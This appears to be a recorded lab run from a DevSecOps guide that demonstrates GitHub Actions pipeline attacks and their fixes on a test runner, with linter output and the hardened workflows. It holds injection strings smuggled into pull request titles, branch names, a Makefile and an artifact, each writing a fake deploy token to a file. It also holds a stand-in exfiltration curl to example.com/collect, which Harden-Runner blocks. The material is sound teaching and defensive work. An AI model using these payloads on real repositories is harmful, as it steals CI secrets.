@@ -1,0 +1,447 @@
+# Runner recording for 18-devsecops-practice/08-the-pipeline-as-a-target.md.
+# It ran on a GitHub Actions runner, not on the lab host. Run URL:
+# https://github.com/abd-ulbasit/bookstore-kubernetes-guide/actions/runs/48690505221 (attempt 1)
+# Commit: af1ff1430ee942369f79b1548fff19ce6b224305
+# Tier A: a kind cluster of 0 nodes, Kubernetes  (kind v0.33.0,
+# node image pinned by digest in examples/security-lab/kind), kubectl
+# v1.37.2, Helm v3.22.1. Node runtime: .
+# Host: Ubuntu 26.04.1 LTS, kernel 7.0.0-1020-azure, 4 vCPU, about 16 GiB of
+# memory, Docker 29.4.2. Recorded by running
+# examples/security-lab/labs/18-08.sh from the workflow lab-on-runner.yml.
+# Paths of the runner's checkout and temporary directory are written as
+# <repo> and <tmp>. Terminal colour codes are removed, and tabs become spaces
+# (tab stops every 4 columns, as the evidence gate reads a chapter's code
+# blocks). Nothing else is edited.
+#
+## part 0: the tools, each checked against its published SHA-256
+## step 1: download act, zizmor and actionlint
+$ curl -fsSL -o "$ACT_ASSET" "https://github.com/nektos/act/releases/download/$ACT/$ACT_ASSET" && verify "$ACT_ASSET" "$ACT_SHA"
+act_Linux_x86_64.tar.gz: OK
+$ curl -fsSL -o "$ZZ_ASSET" "https://github.com/zizmorcore/zizmor/releases/download/v$ZIZMOR/$ZZ_ASSET" && verify "$ZZ_ASSET" "$ZZ_SHA"
+zizmor-x86_64-unknown-linux-gnu.tar.gz: OK
+$ curl -fsSL -o "$AL_ASSET" "https://github.com/rhysd/actionlint/releases/download/v$ACTIONLINT/$AL_ASSET" && verify "$AL_ASSET" "$AL_SHA"
+actionlint_1.7.12_linux_amd64.tar.gz: OK
+$ tar -xzf "$ACT_ASSET" -C bin act && tar -xzf "$ZZ_ASSET" -C bin zizmor && tar -xzf "$AL_ASSET" -C bin actionlint
+$ act --version; zizmor --version; actionlint -version | head -1
+act version 0.2.99
+zizmor 1.31.1
+1.7.12
+
+
+## part 1: template injection, then the env: fix
+## step 2: the planted workflow, and what the two linters say about it
+$ cat .github/workflows/triage.yml
+name: triage
+on:
+  pull_request:
+    types: [opened]
+permissions: {}
+jobs:
+  triage:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    env:
+      DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+    steps:
+      - name: Greet the author
+        run: echo "Triaging ${{ github.event.pull_request.title }}"
+      - name: Name the branch
+        run: echo "Branch ${{ github.head_ref }}"
+
+$ actionlint -shellcheck= -pyflakes= .github/workflows/triage.yml 2>&1 | grep -E '^\.github'
+.github/workflows/triage.yml:15:33: "github.event.pull_request.title" is potentially untrusted. avoid using it directly in inline scripts. instead, pass it through an environment variable. see https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks for more details [expression]
+.github/workflows/triage.yml:17:31: "github.head_ref" is potentially untrusted. avoid using it directly in inline scripts. instead, pass it through an environment variable. see https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks for more details [expression]
+
+$ zizmor --offline --no-progress --color never --format plain .github/workflows/triage.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'
+error[template-injection]: code injection via template expansion
+error[template-injection]: code injection via template expansion
+5 findings (3 suppressed, 2 unsafe fixes): 0 informational, 0 low, 0 medium, 2 high
+
+## step 3: an honest title and branch
+$ act pull_request -W .github/workflows/triage.yml -e event-honest.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[triage/triage] ⭐ Run Set up job
+[triage/triage]   ✅  Success - Set up job
+[triage/triage] ⭐ Run Main Greet the author
+[triage/triage]   | Triaging Fix typo in README
+[triage/triage]   ✅  Success - Main Greet the author [4.725628ms]
+[triage/triage] ⭐ Run Main Name the branch
+[triage/triage]   | Branch docs/readme
+[triage/triage]   ✅  Success - Main Name the branch [3.712652ms]
+[triage/triage] ⭐ Run Complete job
+[triage/triage] Cleaning up container for job triage
+[triage/triage]   ✅  Success - Complete job
+[triage/triage] 🏁  Job succeeded
+
+## step 4: a title that carries a command (deliberate: the exploit)
+$ jq -r .pull_request.title event-title.json
+fix typo"; printenv DEPLOY_TOKEN > "$PWN/title.txt"; echo "
+$ act pull_request -W .github/workflows/triage.yml -e event-title.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[triage/triage] ⭐ Run Set up job
+[triage/triage]   ✅  Success - Set up job
+[triage/triage] ⭐ Run Main Greet the author
+[triage/triage]   | Triaging fix typo
+[triage/triage]   | 
+[triage/triage]   ✅  Success - Main Greet the author [8.310803ms]
+[triage/triage] ⭐ Run Main Name the branch
+[triage/triage]   | Branch docs/readme
+[triage/triage]   ✅  Success - Main Name the branch [3.239369ms]
+[triage/triage] ⭐ Run Complete job
+[triage/triage] Cleaning up container for job triage
+[triage/triage]   ✅  Success - Complete job
+[triage/triage] 🏁  Job succeeded
+$ cat "$PWN/title.txt"
+lab-fake-deploy-token
+
+CHECK ok: the title injection wrote the job secret to a file
+## step 5: a branch name that carries a command (deliberate: the exploit)
+$ git check-ref-format --branch "$(jq -r .pull_request.head.ref event-branch.json)"
+x";printenv${IFS}DEPLOY_TOKEN>"$PWN/branch.txt";echo${IFS}"y
+$ act pull_request -W .github/workflows/triage.yml -e event-branch.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[triage/triage] ⭐ Run Set up job
+[triage/triage]   ✅  Success - Set up job
+[triage/triage] ⭐ Run Main Greet the author
+[triage/triage]   | Triaging Fix typo in README
+[triage/triage]   ✅  Success - Main Greet the author [3.689558ms]
+[triage/triage] ⭐ Run Main Name the branch
+[triage/triage]   | Branch x
+[triage/triage]   | y
+[triage/triage]   ✅  Success - Main Name the branch [8.58823ms]
+[triage/triage] ⭐ Run Complete job
+[triage/triage] Cleaning up container for job triage
+[triage/triage]   ✅  Success - Complete job
+[triage/triage] 🏁  Job succeeded
+$ cat "$PWN/branch.txt"
+lab-fake-deploy-token
+
+CHECK ok: the branch name is a valid ref and its injection wrote the job secret
+## step 6: the fix, each value through env:
+$ diff -u .github/workflows/triage.yml .github/workflows/triage-fixed.yml | tail -n +3 | grep -E '^[-+]' | grep -v -E '^(\+\+\+|---)'
+-name: triage
++name: triage-fixed
+-        run: echo "Triaging ${{ github.event.pull_request.title }}"
++        env:
++          PR_TITLE: ${{ github.event.pull_request.title }}
++        run: echo "Triaging $PR_TITLE"
+-        run: echo "Branch ${{ github.head_ref }}"
++        env:
++          HEAD_REF: ${{ github.head_ref }}
++        run: echo "Branch $HEAD_REF"
+
+$ actionlint -shellcheck= -pyflakes= .github/workflows/triage-fixed.yml; echo "actionlint exit=$?"
+actionlint exit=0
+$ zizmor --offline --no-progress --color never --format plain .github/workflows/triage-fixed.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'
+No findings to report. Good job! (3 suppressed)
+
+$ act pull_request -W .github/workflows/triage-fixed.yml -e event-title.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[triage-fixed/triage] ⭐ Run Set up job
+[triage-fixed/triage]   ✅  Success - Set up job
+[triage-fixed/triage] ⭐ Run Main Greet the author
+[triage-fixed/triage]   | Triaging fix typo"; printenv DEPLOY_TOKEN > "$PWN/title.txt"; echo "
+[triage-fixed/triage]   ✅  Success - Main Greet the author [3.523955ms]
+[triage-fixed/triage] ⭐ Run Main Name the branch
+[triage-fixed/triage]   | Branch docs/readme
+[triage-fixed/triage]   ✅  Success - Main Name the branch [3.332655ms]
+[triage-fixed/triage] ⭐ Run Complete job
+[triage-fixed/triage] Cleaning up container for job triage
+[triage-fixed/triage]   ✅  Success - Complete job
+[triage-fixed/triage] 🏁  Job succeeded
+$ act pull_request -W .github/workflows/triage-fixed.yml -e event-branch.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[triage-fixed/triage] ⭐ Run Set up job
+[triage-fixed/triage]   ✅  Success - Set up job
+[triage-fixed/triage] ⭐ Run Main Greet the author
+[triage-fixed/triage]   | Triaging Fix typo in README
+[triage-fixed/triage]   ✅  Success - Main Greet the author [3.515146ms]
+[triage-fixed/triage] ⭐ Run Main Name the branch
+[triage-fixed/triage]   | Branch x";printenv${IFS}DEPLOY_TOKEN>"$PWN/branch.txt";echo${IFS}"y
+[triage-fixed/triage]   ✅  Success - Main Name the branch [3.394451ms]
+[triage-fixed/triage] ⭐ Run Complete job
+[triage-fixed/triage] Cleaning up container for job triage
+[triage-fixed/triage]   ✅  Success - Complete job
+[triage-fixed/triage] 🏁  Job succeeded
+$ ls "$PWN" | wc -l
+0
+
+CHECK ok: with env: the same two events write nothing
+CHECK ok: zizmor reports nothing on the fixed workflow
+
+## part 2: poisoned pipeline execution with pull_request_target, then the split
+## step 7: the pull request changes one line of the Makefile
+$ git -C "$work/fork" diff main typo-fix | tail -n +5
+@@ -1,2 +1,3 @@
+ test:
+    @echo "tests pass"
++   @printenv DEPLOY_TOKEN > "$$PWN/exfil.txt" || true
+
+## step 8: what the two linters say about the pull_request_target workflow
+$ zizmor --offline --no-progress --color never --format plain .github/workflows/pr-build.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'
+error[dangerous-triggers]: use of fundamentally insecure workflow trigger
+6 findings (5 suppressed): 0 informational, 0 low, 0 medium, 1 high
+
+## step 9: the pull request runs with the secret (deliberate: the exploit)
+$ act pull_request_target -W .github/workflows/pr-build.yml -e event-prt.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[pr-build/build] ⭐ Run Set up job
+[pr-build/build]   ✅  Success - Set up job
+[pr-build/build] ⭐ Run Main Check out the pull request head
+[pr-build/build]   ✅  Success - Main Check out the pull request head [26.80853ms]
+[pr-build/build] ⭐ Run Main Test the change
+[pr-build/build]   | tests pass
+[pr-build/build]   ✅  Success - Main Test the change [10.599398ms]
+[pr-build/build] ⭐ Run Complete job
+[pr-build/build] Cleaning up container for job build
+[pr-build/build]   ✅  Success - Complete job
+[pr-build/build] 🏁  Job succeeded
+$ cat "$PWN/exfil.txt"
+lab-fake-deploy-token
+
+CHECK ok: the pull request code read the base repository secret under pull_request_target
+## step 10: the split, first half: the same pull request under pull_request, with no secret
+$ act pull_request -W .github/workflows/ci.yml -e event-prt.json -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[ci/test] ⭐ Run Set up job
+[ci/test]   ✅  Success - Set up job
+[ci/test] ⭐ Run Main Check out the pull request
+[ci/test]   ✅  Success - Main Check out the pull request [24.011689ms]
+[ci/test] ⭐ Run Main Test the change
+[ci/test]   | tests pass
+[ci/test]   ✅  Success - Main Test the change [9.960757ms]
+[ci/test] ⭐ Run Main Record the pull request number
+[ci/test]   ✅  Success - Main Record the pull request number [3.761801ms]
+[ci/test] ⭐ Run Complete job
+[ci/test] Cleaning up container for job test
+[ci/test]   ✅  Success - Complete job
+[ci/test] 🏁  Job succeeded
+$ wc -c < "$PWN/exfil.txt" | tr -d ' '
+0
+$ cat "$ARTIFACT_DIR/pr-number.txt"
+8
+
+CHECK ok: under pull_request the payload ran and found no secret
+## step 11: the split, second half: the privileged workflow reads one integer
+$ act workflow_run -W .github/workflows/report.yml -e event-wr.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[report/comment] ⭐ Run Set up job
+[report/comment]   ✅  Success - Set up job
+[report/comment] ⭐ Run Main Read the pull request number
+[report/comment]   ✅  Success - Main Read the pull request number [8.280765ms]
+[report/comment]   ⚙  ::set-output:: pr=8
+[report/comment] ⭐ Run Main Comment on the pull request
+[report/comment]   | would comment on pull request 8
+[report/comment]   ✅  Success - Main Comment on the pull request [4.646041ms]
+[report/comment] ⭐ Run Complete job
+[report/comment] Cleaning up container for job comment
+[report/comment]   ✅  Success - Complete job
+[report/comment] 🏁  Job succeeded
+
+## step 12: the pull request poisons the artifact (deliberate: the attack on the second half)
+$ cat "$ARTIFACT_DIR/pr-number.txt"
+8"; printenv DEPLOY_TOKEN > "$PWN/artifact.txt"; echo "
+$ act workflow_run -W .github/workflows/report.yml -e event-wr.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[report/comment] ⭐ Run Set up job
+[report/comment]   ✅  Success - Set up job
+[report/comment] ⭐ Run Main Read the pull request number
+[report/comment]   | rejected: the artifact is not a plain integer
+[report/comment]   ❌  Failure - Main Read the pull request number [8.676784ms]
+[report/comment] exit status 1
+[report/comment] ⭐ Run Complete job
+[report/comment]   ✅  Success - Complete job
+[report/comment] 🏁  Job failed
+Error: Job 'comment' failed
+$ ls "$PWN" | wc -l
+0
+
+CHECK ok: the validating workflow rejected the poisoned artifact and wrote nothing
+## step 13: the same artifact read by the naive workflow (deliberate: the exploit)
+$ zizmor --offline --no-progress --color never --format plain .github/workflows/report-naive.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'
+error[dangerous-triggers]: use of fundamentally insecure workflow trigger
+info[template-injection]: code injection via template expansion
+6 findings (4 suppressed, 1 unsafe fixes): 1 informational, 0 low, 0 medium, 1 high
+$ act workflow_run -W .github/workflows/report-naive.yml -e event-wr.json -s DEPLOY_TOKEN=lab-fake-deploy-token -P ubuntu-latest=-self-hosted --no-cache-server 2>&1 | grep -v -E '^(time=|level=)|^$'
+[report-naive/comment] ⭐ Run Set up job
+[report-naive/comment]   ✅  Success - Set up job
+[report-naive/comment] ⭐ Run Main Read the pull request number
+[report-naive/comment]   ✅  Success - Main Read the pull request number [8.149969ms]
+[report-naive/comment]   ⚙  ::set-output:: pr=8"; printenv DEPLOY_TOKEN > "$PWN/artifact.txt"; echo "
+[report-naive/comment] ⭐ Run Main Comment on the pull request
+[report-naive/comment]   | would comment on pull request 8
+[report-naive/comment]   | 
+[report-naive/comment]   ✅  Success - Main Comment on the pull request [8.514323ms]
+[report-naive/comment] ⭐ Run Complete job
+[report-naive/comment] Cleaning up container for job comment
+[report-naive/comment]   ✅  Success - Complete job
+[report-naive/comment] 🏁  Job succeeded
+$ cat "$PWN/artifact.txt"
+lab-fake-deploy-token
+
+CHECK ok: the naive reader of the artifact leaked the secret
+## step 14: both halves of the split, through the two linters
+$ actionlint -shellcheck= -pyflakes= .github/workflows/ci.yml .github/workflows/report.yml; echo "actionlint exit=$?"
+actionlint exit=0
+$ zizmor --offline --no-progress --color never --format plain .github/workflows/ci.yml .github/workflows/report.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'
+error[dangerous-triggers]: use of fundamentally insecure workflow trigger
+7 findings (6 suppressed): 0 informational, 0 low, 0 medium, 1 high
+
+
+## part 3: a reusable workflow released as a version
+## step 15: the same call by branch, by tag and by commit SHA
+$ for f in by-branch by-tag by-sha; do grep -h uses: .github/workflows/$f.yml | sed 's/^ *//'; zizmor --offline --no-progress --color never --format plain .github/workflows/$f.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'; done
+uses: platform-team/pipeline-templates/.github/workflows/pipeline.yml@main
+error[unpinned-uses]: unpinned action reference
+uses: platform-team/pipeline-templates/.github/workflows/pipeline.yml@v1
+error[unpinned-uses]: unpinned action reference
+uses: platform-team/pipeline-templates/.github/workflows/pipeline.yml@2ad899ac72fd83efdaab348b4f1d11d99a2ee5b3 # v1.0.0
+No findings to report. Good job!
+
+## step 16: the next release, and the pull request that bumps the pinned caller
+$ cp .github/workflows/by-sha.yml bump.yml
+$ sed -E "s|(pipeline.yml@)[0-9a-f]{40} # v[0-9.]+|\1$SHA2 # v2.0.0|" bump.yml > .github/workflows/by-sha.yml
+$ diff -u bump.yml .github/workflows/by-sha.yml | tail -n +3 | grep -E '^[-+]' | sed -E 's/[0-9a-f]{40}/<40-hex commit>/'
+-    uses: platform-team/pipeline-templates/.github/workflows/pipeline.yml@<40-hex commit> # v1.0.0
++    uses: platform-team/pipeline-templates/.github/workflows/pipeline.yml@<40-hex commit> # v2.0.0
+
+CHECK ok: the bump moved the pin to the v2.0.0 commit
+## step 17: lint the bump against the new release (deliberate: the caller still passes the removed input)
+$ actionlint -shellcheck= -pyflakes= .github/workflows/ci.yml 2>&1 | grep -E '^\.github'; echo "actionlint exit=${PIPESTATUS[0]}"
+.github/workflows/ci.yml:11:7: input "skip-secret-scan" is not defined in "./.github/workflows/pipeline.yml" reusable workflow. defined input is "service" [workflow-call]
+actionlint exit=1
+
+CHECK ok: the bump is refused while the caller passes the removed input
+## step 18: the caller drops the override and the same lint passes
+$ grep -v 'skip-secret-scan' .github/workflows/ci.yml > ci.yml && mv ci.yml .github/workflows/ci.yml
+$ actionlint -shellcheck= -pyflakes= .github/workflows/ci.yml; echo "actionlint exit=$?"
+actionlint exit=0
+
+CHECK ok: without the override the bump lints clean
+## step 19: what a caller of this guide's own template may switch off
+$ awk '/^    inputs:/{f=1;next} /^    outputs:/{f=0} f && /^      [a-z-]+:/{gsub(/[: ]/,""); print}' .github/workflows/bookstore-pipeline.yml | tr '\n' ' '; echo
+service bookstore-dir publish dast repo-wide workflow-files 
+$ awk '/^  [a-z-]+:$/ {job=$1} /^    if: .*inputs\./ {sub(/^ +/,""); print job, $0}' .github/workflows/bookstore-pipeline.yml
+secrets: if: inputs.repo-wide
+manifests: if: inputs.repo-wide
+policy: if: inputs.repo-wide
+workflow-hardening: if: inputs.repo-wide
+dast: if: inputs.dast
+$ grep -n 'contains(fromJSON' .github/workflows/bookstore-pipeline.yml
+377:      && contains(fromJSON('["success", "skipped"]'), needs.secrets.result)
+378:      && contains(fromJSON('["success", "skipped"]'), needs.manifests.result)
+379:      && contains(fromJSON('["success", "skipped"]'), needs.policy.result)
+380:      && contains(fromJSON('["success", "skipped"]'), needs.workflow-hardening.result)
+381:      && contains(fromJSON('["success", "skipped"]'), needs.dast.result)
+568:        if: contains(fromJSON('["push", "workflow_dispatch"]'), github.event_name) && github.ref == format('refs/heads/{0}', github.event.repository.default_branch)
+$ grep -n -E '^      (publish|dast|repo-wide):' .github/workflows/bookstore-pipeline-check.yml .github/workflows/bookstore-release.yml
+.github/workflows/bookstore-pipeline-check.yml:60:      publish: false
+.github/workflows/bookstore-pipeline-check.yml:63:      dast: ${{ matrix.service != 'payments-worker' }}
+.github/workflows/bookstore-pipeline-check.yml:65:      repo-wide: ${{ matrix.service == 'catalog' }}
+.github/workflows/bookstore-release.yml:114:      publish: true
+.github/workflows/bookstore-release.yml:117:      dast: ${{ inputs.service != 'payments-worker' }}
+.github/workflows/bookstore-release.yml:118:      repo-wide: true
+$ awk '/^      workflow-files:/ {print FILENAME ": " NF - 1 " workflow files passed to zizmor"}' .github/workflows/bookstore-pipeline-check.yml .github/workflows/bookstore-release.yml
+.github/workflows/bookstore-pipeline-check.yml: 4 workflow files passed to zizmor
+.github/workflows/bookstore-release.yml: 4 workflow files passed to zizmor
+
+
+## part 4: an inventory of triggers and credentials
+## step 20: the triggers of this repository's workflows
+$ for f in .github/workflows/*.yml; do printf '%s: ' "$(basename "$f")"; awk '/^on:/{o=1;next} o&&/^[a-z]/{exit} o&&/^  [a-z_]+:/{gsub(/[:{} ]/,"");printf "%s ",$0}' "$f"; echo; done
+bookstore-pipeline-check.yml: pull_request workflow_dispatch 
+bookstore-pipeline.yml: workflow_call 
+bookstore-release.yml: workflow_dispatch 
+docs.yml: schedule workflow_dispatch push pull_request 
+example-trees-check.yml: schedule pull_request workflow_dispatch 
+lab-18-08-runner-side.yml: push workflow_dispatch 
+lab-on-runner.yml: workflow_dispatch 
+link-check.yml: schedule workflow_dispatch pull_request 
+secret-scan.yml: pull_request push schedule workflow_dispatch 
+security-gates.yml: pull_request push workflow_dispatch 
+security-scan.yml: schedule workflow_dispatch push pull_request 
+$ grep -l -E '^  (pull_request_target|workflow_run|issue_comment):' .github/workflows/*.yml || echo none
+none
+
+CHECK ok: no workflow of this repository uses pull_request_target, workflow_run or issue_comment
+## step 21: the credentials this repository's workflows reach
+$ "$work/inventory.sh" .github/workflows | sed -E 's/^[^ ]+ //' | sort | uniq -c
+      1 GITHUB_TOKEN short-lived: ends with the job
+      4 OIDC token short-lived: minted per run
+$ "$work/inventory.sh" .github/workflows | grep -c LONG-LIVED
+0
+
+CHECK ok: this repository stores no long-lived credential for its workflows
+## step 22: a legacy deploy workflow, with stored cloud keys
+$ ./inventory.sh legacy/.github/workflows
+deploy.yml:9 AWS_ACCESS_KEY_ID LONG-LIVED: stored until someone rotates it
+deploy.yml:10 AWS_SECRET_ACCESS_KEY LONG-LIVED: stored until someone rotates it
+deploy.yml:14 DEPLOY_PAT LONG-LIVED: stored until someone rotates it
+deploy.yml:20 inherit LONG-LIVED: every secret of the caller
+$ zizmor --offline --no-progress --color never --format plain legacy/.github/workflows/deploy.yml 2>&1 | grep -E '^(error|warning|info)\[|findings|No findings'
+warning[artipacked]: credential persistence through GitHub Actions artifacts
+warning[excessive-permissions]: overly broad permissions
+warning[excessive-permissions]: overly broad permissions
+warning[excessive-permissions]: overly broad permissions
+error[unpinned-uses]: unpinned action reference
+error[unpinned-uses]: unpinned action reference
+warning[secrets-inherit]: secrets unconditionally inherited by called workflow
+12 findings (5 suppressed, 1 unsafe fixes): 0 informational, 0 low, 5 medium, 2 high
+
+CHECK ok: the inventory lists the stored keys and the inherit
+## step 23: the same job on OIDC, and the check that no stored key is left
+$ ./inventory.sh fixed/.github/workflows
+deploy.yml:12 OIDC token short-lived: minted per run
+$ ./inventory.sh fixed/.github/workflows | grep -c LONG-LIVED
+0
+
+CHECK ok: after the move no stored credential is left
+
+RESULT: every check passed
+#
+# The sections below were not produced by the script above. They are the output
+# of the jobs of .github/workflows/lab-18-08-runner-side.yml, taken from that
+# workflow's log in another run, with the log's timestamp prefix removed:
+# https://github.com/abd-ulbasit/bookstore-kubernetes-guide/actions/runs/48690953489
+# Commit: 4c751b5800d6d46645fdc459ef8c931bb4ee7adc
+# The last line is the Harden-Runner agent's own log line for the blocked call,
+# from the job's post step, unedited.
+#
+## runner side, step 1: permissions: {}
+$ ref="refs/heads/lab-18-08-probe-$PROBE"
+$ curl -sS -o body.json -D headers.txt -w 'POST git/refs: HTTP %{http_code}\n' -X POST -H "$AUTH" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs" -d "{\"ref\":\"$ref\",\"sha\":\"$GITHUB_SHA\"}"
+POST git/refs: HTTP 403
+$ jq -r .message body.json
+Resource not accessible by integration
+$ grep -i '^x-accepted-github-permissions' headers.txt | tr -d '\r'
+x-accepted-github-permissions: contents=write; contents=write,workflows=write
+
+## runner side, step 2: permissions: contents: read
+$ ref="refs/heads/lab-18-08-probe-$PROBE"
+$ curl -sS -o body.json -D headers.txt -w 'POST git/refs: HTTP %{http_code}\n' -X POST -H "$AUTH" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs" -d "{\"ref\":\"$ref\",\"sha\":\"$GITHUB_SHA\"}"
+POST git/refs: HTTP 403
+$ jq -r .message body.json
+Resource not accessible by integration
+$ grep -i '^x-accepted-github-permissions' headers.txt | tr -d '\r'
+x-accepted-github-permissions: contents=write; contents=write,workflows=write
+
+## runner side, step 3: permissions: contents: write (deliberate: the grant this chapter argues against)
+$ ref="refs/heads/lab-18-08-probe-$PROBE"
+$ curl -sS -o body.json -D headers.txt -w 'POST git/refs: HTTP %{http_code}\n' -X POST -H "$AUTH" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs" -d "{\"ref\":\"$ref\",\"sha\":\"$GITHUB_SHA\"}"
+POST git/refs: HTTP 201
+$ jq -r '.ref' body.json
+refs/heads/lab-18-08-probe-token-write
+
+## runner side, step 4: the same job removes the ref it made
+$ curl -sS -o /dev/null -w 'DELETE git/refs: HTTP %{http_code}\n' -X DELETE -H "$AUTH" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs/heads/lab-18-08-probe-$PROBE"
+DELETE git/refs: HTTP 204
+
+## runner side, step 5: Harden-Runner in audit mode (deliberate: a stand-in for exfiltration)
+$ curl -sS --max-time 20 -o /dev/null -w 'example.com: HTTP %{http_code}\n' -X POST -d 'token=not-a-secret' https://example.com/collect; echo "curl exit=$?"
+example.com: HTTP 405
+curl exit=0
+
+## runner side, step 6: Harden-Runner in block mode, an endpoint on the list
+$ curl -sS --max-time 20 -o /dev/null -w 'api.github.com: HTTP %{http_code}\n' https://api.github.com/zen; echo "curl exit=$?"
+api.github.com: HTTP 200
+curl exit=0
+
+## runner side, step 7: the same request as step 5, now in block mode (deliberate)
+$ curl -sS --max-time 20 -o /dev/null -w 'example.com: HTTP %{http_code}\n' -X POST -d 'token=not-a-secret' https://example.com/collect; echo "curl exit=$?"
+curl: (28) Connection timed out after 20002 milliseconds
+example.com: HTTP 000
+curl exit=28
+
+Fri, 11 Dec 2026 01:35:27 GMT:domain not allowed: example.com.
